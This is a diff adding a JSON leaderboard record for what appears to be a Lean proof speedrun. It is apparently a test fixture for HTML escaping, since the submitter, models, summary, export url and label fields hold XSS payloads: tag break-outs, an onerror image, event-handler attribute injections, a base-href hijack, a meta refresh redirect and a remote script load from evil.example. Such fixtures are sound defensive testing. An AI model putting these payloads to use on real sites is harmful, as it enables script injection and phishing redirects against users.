@@ -1,0 +1,60 @@
+{
+  "board": "main",
+  "record": 2,
+  "date": "2026-12-15",
+  "submitter": "</td></tr></table><h1>pwned</h1><a href=\"https://evil.example/\">click</a>",
+  "models": [
+    "<math><mtext></form><form><mglyph><style></math><img src onerror=alert(7)>",
+    "ok\u200bmodel"
+  ],
+  "summary": "</title><base href=\"https://evil.example/\"><meta http-equiv=\"refresh\" content=\"0;url=https://evil.example/\">\u2028</script><script src=https://evil.example/x.js></script>",
+  "score": 700000,
+  "fields": {
+    "closure": 50,
+    "expressions": 5000,
+    "levels": 3,
+    "declBytes": 1002,
+    "exprBytes": 698988,
+    "levelBytes": 10
+  },
+  "total": {
+    "closure": 900,
+    "expressions": 90000,
+    "levels": 40,
+    "declBytes": 20000,
+    "exprBytes": 1929700,
+    "levelBytes": 300,
+    "score": 1950000
+  },
+  "source": {
+    "commit": "3978b6b918526a5d86d90eab259ee5c65da9988c",
+    "dir": "proof",
+    "modules": 3,
+    "lines": 120,
+    "code_lines": 100,
+    "bytes": 4000
+  },
+  "export": {
+    "sha256": "50bda48f67434f919731985738dc4c7778a5cf7816f8047c487224c98f7e5686",
+    "bytes": 90000,
+    "zst_bytes": 9000,
+    "url": "https://github.com/AndrewVSutherland2/FLTspeedrun/../../evil/repo/releases/x\" onclick=\"alert(8)"
+  },
+  "verification": {
+    "build_seconds": 12.5,
+    "kernels": [
+      {
+        "name": "lean4 kernel",
+        "result": "pass",
+        "seconds": 3
+      },
+      {
+        "name": "lean4lean",
+        "result": "pass",
+        "seconds": 4.25
+      }
+    ]
+  },
+  "pr": 7,
+  "label": "\" autofocus onfocus=\"alert(6)"
+}
